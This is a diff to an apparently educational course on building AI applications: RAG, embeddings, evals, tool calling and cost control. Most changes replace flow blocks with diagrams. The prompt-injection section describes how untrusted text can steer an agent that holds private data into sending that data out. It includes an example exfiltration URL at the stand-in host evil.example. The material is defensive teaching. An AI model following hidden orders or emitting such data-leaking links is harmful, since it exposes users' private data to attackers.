@@ -53,6 +53,15 @@ You can't remove it completely, but you can design for it:
 
 ## Three ways to improve results
 
+```diagram
+= Start at the left. Each step costs more work than the one before it.
+p: file | Better prompt / minutes | 0,0
+r: search | Add your data / days | 1.3,0
+f: worker | Fine-tuning / weeks | 2.6,0
+p -> r: not enough?
+r -> f: still not?
+```
+
 | Way | Use it when | Effort |
 |---|---|---|
 | Better prompt | always first | minutes |
@@ -505,6 +514,21 @@ Real vectors have no such readable meanings, but the calculation is the same.
 
 ## A real model, free, on your computer
 
+```diagram
+= Documents are processed once. Each question needs only one small calculation and a comparison.
+d: file | Your documents | 0,0
+m: ai | Embedding model | 1.3,0
+v: db | Vectors / saved | 2.6,0
+q: user | Question | 0,1
+n: ai | The same model | 1.3,1
+r: search | Closest texts | 2.6,1+
+d -> m: once
+m -> v
+q -> n: every time
+n -> r
+v -> r
+```
+
 ```python
 # pip install sentence-transformers      (a large download the first time)
 from sentence_transformers import SentenceTransformer
@@ -641,14 +665,30 @@ Keep a dict from ID to vector, so replacing is automatic. Before dividing, check
 @@ lesson | ai-rag | RAG: answers from your documents | 55
 The model doesn't know your company's handbook. **Retrieval-augmented generation** (RAG) finds the relevant parts and puts them into the prompt.
 
-```flow
-Documents > Split into chunks > Embed > Store
-Question > Search > Best chunks + question > Model > Answer with sources
+> If all your documents fit easily into the context window, skip the search and send them all. It's simpler, and it can't miss anything. RAG is for when they don't fit, or when sending everything each time costs too much.
+
+```diagram
+= Two separate jobs: preparing the documents, and answering. Bad answers usually start in the search.
+[ Before, once for each document | 0,0 | 3,0 ]
+[ For each question | 0,1.4 | 3,1.4 ]
+d: file | Documents | 0,0
+c: worker | Cut into pieces | 1,0
+e: ai | Embed | 2,0
+i: db | Index | 3,0
+q: user | Question | 0,1.4
+s: search | Best 5 pieces | 1,1.4
+m: ai | Model | 2,1.4
+a: ok | Answer / with sources | 3,1.4+
+d -> c
+c -> e
+e -> i
+q -> s
+i -> s
+s -> m
+m -> a
 ```
 
 The first row runs when documents change. The second runs for each question.
-
-> If all your documents fit easily into the context window, skip the search and send them all. It's simpler, and it can't miss anything. RAG is for when they don't fit, or when sending everything each time costs too much.
 
 ## Chunking
 
@@ -818,8 +858,18 @@ for n in (20, 100, 500):
 
 ## The loop
 
-```flow
-Look at failures > Find the most common cause > Change one thing > Run the evals > Keep it or undo it
+```diagram
+= Change one thing, measure, keep it or throw it away. Real mistakes from users become new tests.
+t: file | Test set | 0,0
+r: ai | Run the app | 1.3,0
+g: search | Grade / code, model, you | 2.6,0
+c: worker | Change one thing | 2.6,1
+k: ok | Better? Keep it | 1.3,1+
+t -> r
+r -> g
+g -> c: read the mistakes
+c -> k
+k -> r: again
 ```
 
 The first step matters most. **Read the actual outputs**, 30 at a time, and note why each fails. An hour of that teaches more than any dashboard.
@@ -913,10 +963,6 @@ Put the `try` around both the app call and the check, inside the loop. `True` co
 @@ lesson | ai-tools | Giving a model tools | 55
 A model can only produce text. **Tools** let it act: look up an order, run a calculation, search your database. The model never runs anything itself. It *asks*, your code decides and runs it, and you send back the result.
 
-```flow
-User asks > Model: call get_order("A-17") > Your code runs it > Result goes back > Model answers
-```
-
 ## Describing a tool
 
 ```python
@@ -935,6 +981,18 @@ tools = [{
 The description is a prompt. Say what it does, **when to use it**, what the inputs look like and what comes back. A vague description is the most common reason why a model picks the wrong tool.
 
 ## The loop
+
+```diagram
+= The model only asks for a tool. Your code decides, runs it, and sends the result back.
+u: user | Question | 0,0
+c: server | Your code | 1.3,0
+m: ai | Model | 2.8,0
+t: worker | Tool / runs on your side | 1.3,1
+u -> c
+c -> m: question, tools
+m -> c: please call it
+c <-> t: check, then run
+```
 
 ```python
 messages = [{"role": "user", "content": question}]
@@ -1212,15 +1270,22 @@ There is **no complete solution**. Better prompts and filters lower the risk, bu
 
 ## The dangerous combination
 
+```diagram
+= Any two of these are fine. All three together let a stranger's text send your data away.
+p: db | Private data | 0,0
+u: file | Text from strangers | 0,1!
+a: ai | Your agent | 1.4,0.5
+o: cloud | Way to the outside | 2.8,0.5!
+p -> a
+u -> a: !hidden orders
+a -> o: !your data
+```
+
 An attack needs three things together:
 
 1. Access to **private data**
 2. Contact with **untrusted text** (web pages, emails, uploads, and also tool results)
 3. A way to **send data out** (email, web requests, even an image link)
-
-```flow
-Attacker's text in an email > Your agent reads it > Agent reads private files > Agent sends them out
-```
 
 **Take one away** and the theft fails. An assistant that reads your mail and the web, but can only show text to you, is far safer than one that can also send. Watch for hidden exits: an image address in the answer like `https://evil.example/x.png?data=...` sends data as soon as the browser loads it.
 
@@ -1334,6 +1399,21 @@ Never search for the host inside the text of the URL. Take it apart with `urlspl
 A demo works once. A product works on a bad day, for thousands of people, at a price you can afford. You know most of the tools already from system design.
 
 ## Cost
+
+```diagram
+= Every step on the way can answer earlier, and cheaper, than the big model.
+u: user | Request | 0,0
+c: cache | Seen before? | 1.1,0
+s: ai | Small model / easy cases | 2.2,0
+b: ai | Big model / the rest | 3.3,0
+r: ok | Answer | 2.2,1.1+
+u -> c
+c -> s: no
+s -> b: too hard
+c --> r: yes
+s -> r
+b -> r
+```
 
 Input and output tokens are priced separately, and output usually costs several times more. The prices here are examples; look up the current ones.
 
